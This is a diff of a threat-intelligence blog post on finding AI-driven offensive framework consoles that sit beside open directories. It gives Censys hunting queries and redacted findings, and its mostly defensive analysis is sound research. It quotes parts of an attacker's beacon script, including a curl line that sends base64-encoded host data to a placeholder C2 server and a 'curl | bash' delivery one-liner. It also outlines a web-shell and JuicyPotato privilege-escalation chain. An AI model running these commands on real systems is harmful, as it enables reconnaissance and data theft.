@@ -13,7 +13,11 @@ titleImage: /images/blog/lo-p1-title.jpg
 
 Agentic offensive frameworks (AOFs) are LLM-driven consoles that automate reconnaissance, exploitation and reporting. They are no longer only research projects: ARTEX, for example, has been [used in intrusions against South Korean financial organisations](https://hunt.io/blog/artex-south-korea-bank-infrastructure). Their infrastructure is now observable at internet scale, and so are their operators' mistakes.
 
-Using passive [Censys](https://platform.censys.io) data and console fingerprints from the open-source [Athar](https://github.com/Athar-HQ/Athar) rule collection, we looked for hosts that serve an AOF console and an open directory from the same IP address. A first pass with favicon fingerprints for 13 frameworks found **90 hosts** across five families. A second pass with the same Athar rule selection Part 2 uses on Hunt.io, 42 AOF frameworks, found **171 hosts** across seven families. On the hosts we examined in depth, the exposed directories revealed [tunnelling tools, out-of-band callback listeners, a file named as validated tokens and what is probably a TLS private key](#antifox-an-operators-entire-working-directory-exposed). They also showed [a post-exploitation beacon aimed at Java applications](#artex-one-script-that-profiles-its-victim), [a Windows privilege-escalation kit](#cyberstrikeai-a-windows-post-exploitation-kit-on-standby), and [what appears to be a full CyberStrikeAI backup and database dump](#cyberstrikeai-the-whole-platform-up-for-download), mirrored on four hosts.
+Using passive [Censys](https://platform.censys.io) data and console fingerprints from the open-source [Athar](https://github.com/Athar-HQ/Athar) rule collection, we looked for hosts that serve an AOF console and an open directory from the same IP address.
+
+A first pass with favicon fingerprints for 13 frameworks found **90 hosts** across five families. A second pass with the same Athar rule selection Part 2 uses on Hunt.io, 42 AOF frameworks, found **171 hosts** across seven families.
+
+On the hosts we examined in depth, the exposed directories revealed [tunnelling tools, out-of-band callback listeners, a file named as validated tokens and what is probably a TLS private key](#antifox-an-operators-entire-working-directory-exposed). They also showed [a post-exploitation beacon aimed at Java applications](#artex-one-script-that-profiles-its-victim), [a Windows privilege-escalation kit](#cyberstrikeai-a-windows-post-exploitation-kit-on-standby), and [what appears to be a full CyberStrikeAI backup and database dump](#cyberstrikeai-the-whole-platform-up-for-download), mirrored on four hosts.
 
 **Key judgments**
 
@@ -38,9 +42,13 @@ AOF consoles are typically self-hosted web applications. The same code is freque
 - **scan** live hosts to confirm what a search engine returned;
 - **verify** it against its tests, so a rule that stops matching its own example cannot be merged.
 
-AOF infrastructure was Athar's first use case. Without a shared, tested source of truth, every hunt is republished as a separate query string for each engine. Those strings drift apart, break when an engine changes its syntax (Censys retired Legacy Search in September 2026), and cannot be tested. With one rule per framework as the reference, AI offensive tooling can be tracked as a population, with deployments counted, rebrands followed and families compared, rather than as a scattering of individual hosts.
+AOF infrastructure was Athar's first use case. Without a shared, tested source of truth, every hunt is republished as a separate query string for each engine. Those strings drift apart, break when an engine changes its syntax (Censys retired Legacy Search in September 2026), and cannot be tested.
 
-Athar publishes every converted query in a public [query browser](https://athar-hq.github.io/Athar/#t=censys&c=offensive-tool). A hunter picks a platform (seven search engines, plus Nuclei and Nmap), picks a service and copies a tested query, labelled *exact*, *approximate*, *superset* or *unsupported* according to how faithfully it carries the rule. At the time of writing, the offensive-tool category alone covers 77 services and 137 rules, and 307 of Athar's 329 rules can be expressed on Censys. Every hunting query in this post can be reproduced from it.
+With one rule per framework as the reference, AI offensive tooling can be tracked as a population, with deployments counted, rebrands followed and families compared, rather than as a scattering of individual hosts.
+
+Athar publishes every converted query in a public [query browser](https://athar-hq.github.io/Athar/#t=censys&c=offensive-tool). A hunter picks a platform (seven search engines, plus Nuclei and Nmap), picks a service and copies a tested query, labelled *exact*, *approximate*, *superset* or *unsupported* according to how faithfully it carries the rule.
+
+At the time of writing, the offensive-tool category alone covers 77 services and 137 rules, and 307 of Athar's 329 rules can be expressed on Censys. Every hunting query in this post can be reproduced from it.
 
 ![Athar's query browser, filtered to offensive tools on Censys](/images/blog/lo-p1-figure-01.png)
 
@@ -50,7 +58,9 @@ Athar publishes every converted query in a public [query browser](https://athar-
 
 A console proves only that an AOF is deployed. Red teams and researchers run these frameworks too. What separates an operation from a lab is what surrounds the console.
 
-An open directory on the same host is often the clearest answer. On operator infrastructure, listings routinely expose tooling, target lists, logs and harvested credentials, and internet scanners already index them. For AOFs the stakes are higher, because the framework itself produces structured artefacts such as task logs, findings and reports. Detecting the co-location turns a fingerprint into intelligence. It separates active operations from idle deployments, indicates what an operator is targeting, and identifies infrastructure to block, report or monitor.
+An open directory on the same host is often the clearest answer. On operator infrastructure, listings routinely expose tooling, target lists, logs and harvested credentials, and internet scanners already index them.
+
+For AOFs the stakes are higher, because the framework itself produces structured artefacts such as task logs, findings and reports. Detecting the co-location turns a fingerprint into intelligence. It separates active operations from idle deployments, indicates what an operator is targeting, and identifies infrastructure to block, report or monitor.
 
 ## Methodology
 
@@ -72,7 +82,9 @@ and (host.services.endpoints.http.html_title: "Index of /"
 
 Censys also offers an `OPEN_DIRECTORY` label to all Platform users. Customers with the Adversary Investigation module also get parsed listing metadata (`open_directory.files.*`) and a **Suspicious Directory** threat tag ([Censys docs](https://docs.censys.com/docs/platform-open-directory-data-threats)). Both passes match on page titles because they are transparent and available on every account tier. A variant based on the label is planned.
 
-First-pass counts were collected on 14 December 2026 and second-pass counts on 16 December 2026. No IP addresses or hostnames of the hosts we found are published in either part of this series: red teams and researchers run these frameworks too, and some of the hosts expose data that belongs to third parties. The screenshots are redacted accordingly. Nothing that could identify a victim is published either: no target names or domains, and nothing from credential or token files, which we did not open.
+First-pass counts were collected on 14 December 2026 and second-pass counts on 16 December 2026. No IP addresses or hostnames of the hosts we found are published in either part of this series: red teams and researchers run these frameworks too, and some of the hosts expose data that belongs to third parties.
+
+The screenshots are redacted accordingly. Nothing that could identify a victim is published either: no target names or domains, and nothing from credential or token files, which we did not open.
 
 ## Findings
 
@@ -108,7 +120,11 @@ The second-pass queries are the Censys conversions in [Athar's query browser](ht
 
 ## Framework walkthrough
 
-The walkthrough uses the first-pass result cards from 14 December, so its counts (67 ARTEX hosts, for example) differ from the second-pass totals above; every count in this post comes from the free Censys tier on the day stated. Each family with hits in the first pass is covered in the same order: the top Censys result, our reading of it, and the exact rule that produced it. The result cards show Censys labels, detected software, exposed services and the fields that matched. By 15 December ARTEX and CyberStrikeAI had each gained hosts, and CyberStrikeAI had reached 16. That churn is itself a finding.
+The walkthrough uses the first-pass result cards from 14 December, so its counts (67 ARTEX hosts, for example) differ from the second-pass totals above; every count in this post comes from the free Censys tier on the day stated.
+
+Each family with hits in the first pass is covered in the same order: the top Censys result, our reading of it, and the exact rule that produced it. The result cards show Censys labels, detected software, exposed services and the fields that matched.
+
+By 15 December ARTEX and CyberStrikeAI had each gained hosts, and CyberStrikeAI had reached 16. That churn is itself a finding.
 
 **ARTEX** returned 67 co-located hosts, by far the largest share of the dataset. Figure 3 shows the top result.
 
@@ -116,7 +132,11 @@ The walkthrough uses the first-pass result cards from 14 December, so its counts
 
 *Figure 3. Top ARTEX result: SSH, a Python directory listing on port 8000 and the ARTEX console on port 8787 (IP redacted).*
 
-ARTEX is the largest and most dispersed cluster in the dataset, with hosts across North America, Europe, the Middle East and East and Southeast Asia. The top result is representative. It runs SSH, a Python `SimpleHTTP` listing on port 8000 and the ARTEX console on port 8787, and Censys labels it `AI` and `OPEN_DIRECTORY`. The matched fields show three independent signals on one host: the favicon hash and console title on 8787, and the directory listing on 8000. The geographic spread is consistent with many independent users, although one operator can rent servers in many countries.
+ARTEX is the largest and most dispersed cluster in the dataset, with hosts across North America, Europe, the Middle East and East and Southeast Asia. The top result is representative. It runs SSH, a Python `SimpleHTTP` listing on port 8000 and the ARTEX console on port 8787, and Censys labels it `AI` and `OPEN_DIRECTORY`.
+
+The matched fields show three independent signals on one host: the favicon hash and console title on 8787, and the directory listing on 8000.
+
+The geographic spread is consistent with many independent users, although one operator can rent servers in many countries.
 
 **Hunting query (Censys CenQL).** The query below reproduces this result set and can be dropped into your own tooling. [Run it in Censys ↗](https://platform.censys.io/search?q=%28host.services%3A%20%28%28endpoints.http.favicons.hash_shodan%20%3D%20%22-576220750%22%20or%20endpoints.http.favicons.hash_shodan%20%3D%20%22-1898746557%22%29%20and%20not%20endpoints.http.html_title%3A%20%22ScopeWeaver%22%29%29%20and%20%28host.services.endpoints.http.html_title%3A%20%22Index%20of%20/%22%20or%20host.services.endpoints.http.html_title%3A%20%22Directory%20listing%20for%20/%22%29)
 
@@ -206,7 +226,9 @@ and (
 
 *Figure 6. Top Cairn result: the console on port 8000, Index of / listings on ports 80 and 443, and VPN services (IP redacted).*
 
-Cairn's three hosts are split between Central Europe and Singapore. The top result sits on a large cloud provider's network and runs a dense mix of services. The console is on port 8000 and `Index of /` listings are on 80 and 443, alongside L2TP, IKE and NTP. Censys labels it `AI`, `REMOTE_ACCESS`, `VPN` and `WEAK_KEY_EXCHANGE`. That profile fits a general-purpose cloud host as well as dedicated attack infrastructure, so ownership of the listing should be confirmed before drawing conclusions.
+Cairn's three hosts are split between Central Europe and Singapore. The top result sits on a large cloud provider's network and runs a dense mix of services. The console is on port 8000 and `Index of /` listings are on 80 and 443, alongside L2TP, IKE and NTP. Censys labels it `AI`, `REMOTE_ACCESS`, `VPN` and `WEAK_KEY_EXCHANGE`.
+
+That profile fits a general-purpose cloud host as well as dedicated attack infrastructure, so ownership of the listing should be confirmed before drawing conclusions.
 
 **Hunting query (Censys CenQL).** The query below reproduces this result set and can be dropped into your own tooling. [Run it in Censys ↗](https://platform.censys.io/search?q=%28host.services.endpoints.http.favicons.hash_shodan%20%3D%20%22762324858%22%29%20and%20%28host.services.endpoints.http.html_title%3A%20%22Index%20of%20/%22%20or%20host.services.endpoints.http.html_title%3A%20%22Directory%20listing%20for%20/%22%29)
 
@@ -238,7 +260,11 @@ and (
 
 ## Deep dive: inside the open directories
 
-Censys stores the HTTP response body it captures during each scan, so for a directory listing the stored body *is* the listing. We used those stored responses to examine the hosts below without touching operator infrastructure. A direct visit discloses the analyst's IP address to the operator and risks loading hostile content, so we made only two, deliberate exceptions on 15 December 2026: we opened the ARTEX listing and read its `fj.sh` script as plain text, and we requested the AntiFox listing on port 80, which no longer answered. Nothing was saved or executed. Elsewhere, the analysis rests on file and folder names, which show what operators are doing but not what the files contain.
+Censys stores the HTTP response body it captures during each scan, so for a directory listing the stored body *is* the listing. We used those stored responses to examine the hosts below without touching operator infrastructure.
+
+A direct visit discloses the analyst's IP address to the operator and risks loading hostile content, so we made only two, deliberate exceptions on 15 December 2026: we opened the ARTEX listing and read its `fj.sh` script as plain text, and we requested the AntiFox listing on port 80, which no longer answered.
+
+Nothing was saved or executed. Elsewhere, the analysis rests on file and folder names, which show what operators are doing but not what the files contain.
 
 In the screenshots that follow, the yellow highlights with amber outlines are ours. They mark the lines discussed in the text.
 
@@ -250,7 +276,9 @@ AntiFox returned only one host, but it turned out to be the most revealing machi
 
 *Figure 8. AntiFox host summary on 14 December 2026: 12 exposed services on a US virtual private server (IP and domains redacted).*
 
-The host's forward DNS includes a cryptocurrency-themed domain. On 14 December the AntiFox console listened on port 8787. A Python `SimpleHTTP/0.6` server on Python 3.13.5 published the same directory on ports 80 and 443 (both listings had the same body hash), and port 8080 carried a further open-directory label. The SMTP service on port 25 identified itself as `sink`, which points to a mail sink built to capture inbound email rather than a real mail server.
+The host's forward DNS includes a cryptocurrency-themed domain. On 14 December the AntiFox console listened on port 8787. A Python `SimpleHTTP/0.6` server on Python 3.13.5 published the same directory on ports 80 and 443 (both listings had the same body hash), and port 8080 carried a further open-directory label.
+
+The SMTP service on port 25 identified itself as `sink`, which points to a mail sink built to capture inbound email rather than a real mail server.
 
 ![The AntiFox open directory with tunnelling tools and crack, dump and exfil folders highlighted](/images/blog/lo-p1-figure-09.png)
 
@@ -267,7 +295,11 @@ The listing holds more than 150 entries, and it is the operator's home directory
 | Campaigns | `i219773_campaign.py`, `i219773_ssh_camp.py`, `pairscamp.py` |
 | Key material | `i2605.crt`, `i2605.key`, `.ssh/` |
 
-Three details stand out. First, most files carry an `i<number>_` prefix, which looks like per-task numbering, consistent with an agent framework that opens a numbered job for each target or objective. Second, a file named `i1778_tokens_ok.txt` beside `i1778_claim_orgs.json` suggests a batch of credentials or tokens that were checked and confirmed as working. Third, a folder dated `export_ag_20261202` shows the host was in active use in early December 2026. The `i2605.key` file beside `i2605.crt` is probably the private key for that certificate. If so, any visitor could impersonate the operator's own listeners.
+Three details stand out. First, most files carry an `i<number>_` prefix, which looks like per-task numbering, consistent with an agent framework that opens a numbered job for each target or objective.
+
+Second, a file named `i1778_tokens_ok.txt` beside `i1778_claim_orgs.json` suggests a batch of credentials or tokens that were checked and confirmed as working.
+
+Third, a folder dated `export_ag_20261202` shows the host was in active use in early December 2026. The `i2605.key` file beside `i2605.crt` is probably the private key for that certificate. If so, any visitor could impersonate the operator's own listeners.
 
 ![The AntiFox console service on port 8787, IP redacted](/images/blog/lo-p1-figure-10.png)
 
@@ -320,14 +352,18 @@ echo "=== PORTS ==="; (ss -lntp 2>/dev/null || netstat -lntp 2>/dev/null) | head
 echo "=== APP ==="; ls -l /proc/1/cwd 2>/dev/null; tr '\0' ' ' < /proc/1/cmdline 2>/dev/null; echo
 ```
 
-The port listing, with `ss` falling back to `netstat` on older systems, maps the services bound to the host: databases, caches and admin interfaces that become lateral-movement targets. The `/proc/1` probe is the subtlest part of the script. Process 1 is the init system on an ordinary server, but inside a container it is the application itself. Reading its working directory and command line therefore answers two questions at once: is this a container, and what exactly is the workload?
+The port listing, with `ss` falling back to `netstat` on older systems, maps the services bound to the host: databases, caches and admin interfaces that become lateral-movement targets.
+
+The `/proc/1` probe is the subtlest part of the script. Process 1 is the init system on an ordinary server, but inside a container it is the application itself. Reading its working directory and command line therefore answers two questions at once: is this a container, and what exactly is the workload?
 
 ```bash
 B=$(base64 -w0 "$O" 2>/dev/null || base64 "$O" | tr -d '\n')
 curl -s --max-time 8 "http://<C2>:8000/out/$B" >/dev/null 2>&1
 ```
 
-The report is base64-encoded into a single line, with a fallback for minimal `base64` builds that lack `-w0`, and appended to the URL path of one silent GET request to the staging server. No receiving endpoint is needed. Python's `http.server` logs every request line, 404s included, so the operator decodes the report straight from the server log while the victim sees nothing. The channel costs nothing, blends into ordinary web traffic and reuses a port that is already open.
+The report is base64-encoded into a single line, with a fallback for minimal `base64` builds that lack `-w0`, and appended to the URL path of one silent GET request to the staging server.
+
+No receiving endpoint is needed. Python's `http.server` logs every request line, 404s included, so the operator decodes the report straight from the server log while the victim sees nothing. The channel costs nothing, blends into ordinary web traffic and reuses a port that is already open.
 
 It is a post-exploitation triage beacon, not malware in the persistent sense. It is delivered by a one-liner such as `curl http://<C2>:8000/fj.sh | bash` immediately after remote code execution against a Java web application, and its output feeds the agent's next decision. The heavy use of fallbacks (`ss` or `netstat`, two `base64` forms, errors suppressed everywhere) reads like code written to run unattended across many unknown targets.
 
@@ -350,7 +386,9 @@ Two files are enough to reconstruct an attack chain. This CyberStrikeAI host kee
 
 *Figure 13. A CyberStrikeAI host staging JuicyPotato.exe and an ASPX web shell on port 8081, beside the console on port 8090 (IP redacted).*
 
-The host, on a Beijing data-centre network, serves a two-file listing on port 8081, next to its console on 8090: `JuicyPotato.exe` and `zz_9f3a.aspx`. JuicyPotato is a well-known Windows privilege-escalation tool that abuses service-account token impersonation to reach SYSTEM. The randomly named `.aspx` file is consistent with a web shell staged for IIS. Together they describe a classic chain: plant an ASPX web shell on an IIS server, land as the low-privilege application-pool identity, then run JuicyPotato to escalate to SYSTEM. The Linux host is only the staging point; the targets are probably Windows web servers.
+The host, on a Beijing data-centre network, serves a two-file listing on port 8081, next to its console on 8090: `JuicyPotato.exe` and `zz_9f3a.aspx`. JuicyPotato is a well-known Windows privilege-escalation tool that abuses service-account token impersonation to reach SYSTEM.
+
+The randomly named `.aspx` file is consistent with a web shell staged for IIS. Together they describe a classic chain: plant an ASPX web shell on an IIS server, land as the low-privilege application-pool identity, then run JuicyPotato to escalate to SYSTEM. The Linux host is only the staging point; the targets are probably Windows web servers.
 
 ### CyberStrikeAI: the whole platform up for download
 
@@ -360,13 +398,19 @@ The most consequential exposure in the dataset is also the simplest listing: two
 
 *Figure 14. The identical listing served by four CyberStrikeAI hosts: a 148 MB platform backup and a 129 MB database dump (IP and file timestamps redacted).*
 
-Four CyberStrikeAI hosts in the same /24 on one provider serve an identical `Index of /` listing on port 8899. It holds two files dated 5 December 2026: `csai-<timestamp>.tgz` (148 MB) and `csai-db-<timestamp>.db.gz` (129 MB). The names point to a full CyberStrikeAI installation backup and a dump of its database, both taken on 4 December. The console assets on these hosts carry version strings dated as late as 15 November 2026, for features such as a vulnerability workspace and a domain browser.
+Four CyberStrikeAI hosts in the same /24 on one provider serve an identical `Index of /` listing on port 8899. It holds two files dated 5 December 2026: `csai-<timestamp>.tgz` (148 MB) and `csai-db-<timestamp>.db.gz` (129 MB).
+
+The names point to a full CyberStrikeAI installation backup and a dump of its database, both taken on 4 December. The console assets on these hosts carry version strings dated as late as 15 November 2026, for features such as a vulnerability workspace and a domain browser.
 
 An AOF database typically holds projects, targets, task history and findings. If that is what this archive contains, it is the operator's entire operational record, published on four addresses. We did not download it. This is the most significant exposure in the dataset.
 
 ### A shared lineage
 
-ARTEX, AntiFox and ScopeWeaver appear to share one codebase, and Athar's ARTEX family rule already encodes this. Most rebrands of the console keep the phrase "Autonomous Penetration Testing Console", in one of several languages, in the page title, so a title search finds most of them. OPX is an exception: it changes that part of the title and has its own rule. The AntiFox and ARTEX consoles examined above fit the pattern. Both consoles run on Next.js, listen on port 8787 and use the title `<NAME> — 自主渗透测试控制台`. ScopeWeaver's rule targets the same title, and ARTEX shares a favicon with ScopeWeaver. Treating these deployments as one family rather than separate tools means a title condition in each language can track most of them. For the Chinese title:
+ARTEX, AntiFox and ScopeWeaver appear to share one codebase, and Athar's ARTEX family rule already encodes this. Most rebrands of the console keep the phrase "Autonomous Penetration Testing Console", in one of several languages, in the page title, so a title search finds most of them. OPX is an exception: it changes that part of the title and has its own rule.
+
+The AntiFox and ARTEX consoles examined above fit the pattern. Both consoles run on Next.js, listen on port 8787 and use the title `<NAME> — 自主渗透测试控制台`. ScopeWeaver's rule targets the same title, and ARTEX shares a favicon with ScopeWeaver.
+
+Treating these deployments as one family rather than separate tools means a title condition in each language can track most of them. For the Chinese title:
 
 ```
 host.services.endpoints.http.html_title: "自主渗透测试控制台"
@@ -380,7 +424,9 @@ Athar's query browser makes the family explicit. Its ARTEX entry lists AntiFox, 
 
 ## Conclusion
 
-AI is compressing the time it takes to run an offensive operation, but it has not improved operator discipline. Many operators, most of them running ARTEX, serve their working files from the same host as their console. For hunters, that is a passive signal that few hosts match at any one moment, and it turns an infrastructure fingerprint into visibility of what these frameworks are actually used for. Portable, tested rules such as Athar's make that visibility repeatable across search engines and durable across rebrands.
+AI is compressing the time it takes to run an offensive operation, but it has not improved operator discipline. Many operators, most of them running ARTEX, serve their working files from the same host as their console.
+
+For hunters, that is a passive signal that few hosts match at any one moment, and it turns an infrastructure fingerprint into visibility of what these frameworks are actually used for. Portable, tested rules such as Athar's make that visibility repeatable across search engines and durable across rebrands.
 
 *Coming soon: Leaky Operators, Part 2: Re-running the Hunt on Hunt.io. It runs 42 AOF frameworks from Athar through Hunt.io, covers Pojun, and uses Hunt.io's AttackCapture copies to look inside the directories, including the full source of an ARTEX fork.*
 
